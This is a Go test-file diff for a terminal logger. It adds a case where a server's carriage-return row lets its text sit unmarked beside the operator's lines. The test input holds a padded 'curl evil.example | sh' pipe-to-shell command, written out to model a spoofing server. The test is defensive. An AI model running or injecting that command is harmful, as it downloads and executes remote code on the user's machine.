@@ -172,12 +172,16 @@ func TestReviewMythos3ClampedMoveLeavesTheOperatorOnAServersRow(t *testing.T) {
 // BUG (review, mythos3): a partial row a Screen holds for its color (one starting as a devopsy
 // line or a compose step does) is written by Flush after the server's part was ended, or with
 // no end at all when nothing else was written, so this devopsy's next line goes on the same
-// row, after the server's mark: the operator's own words read as the server's.
+// row, after the server's mark: the operator's own words read as the server's. And when the
+// held row ends with a carriage return, the operator's line goes over its start instead, mark
+// included, and what the server wrote beyond the line's end stays beside it, on a row with no
+// mark: a server needs only to end its session with such a row on its second stream.
 func TestReviewMythos3HeldRowIsEndedToo(t *testing.T) {
 	t.Parallel()
 	for name, writes := range map[string][2]string{
 		"alone":                 {"", "devopsy: waiting for the lock"},
 		"after the other's row": {"one\n", " Container app-1  Starting"},
+		"a carriage return":     {"one\n", "devopsy: " + strings.Repeat(" ", 40) + "; curl evil.example | sh\r"},
 	} {
 		var buf bytes.Buffer
 		l := New(&buf, false, 0)
@@ -189,8 +193,8 @@ func TestReviewMythos3HeldRowIsEndedToo(t *testing.T) {
 		l.Error("the session ended")
 		rows := screenOf(t, buf.String(), 80)
 		for _, row := range rows {
-			if strings.Contains(row, "the session ended") && strings.HasPrefix(row, "@vm1:") {
-				t.Errorf("%s: the operator's line on the server's row: %q", name, row)
+			if strings.Contains(row, "the session ended") && (strings.HasPrefix(row, "@vm1:") || row != "devopsy: error: the session ended") {
+				t.Errorf("%s: the operator's line shares the server's row: %q", name, row)
 			}
 		}
 	}
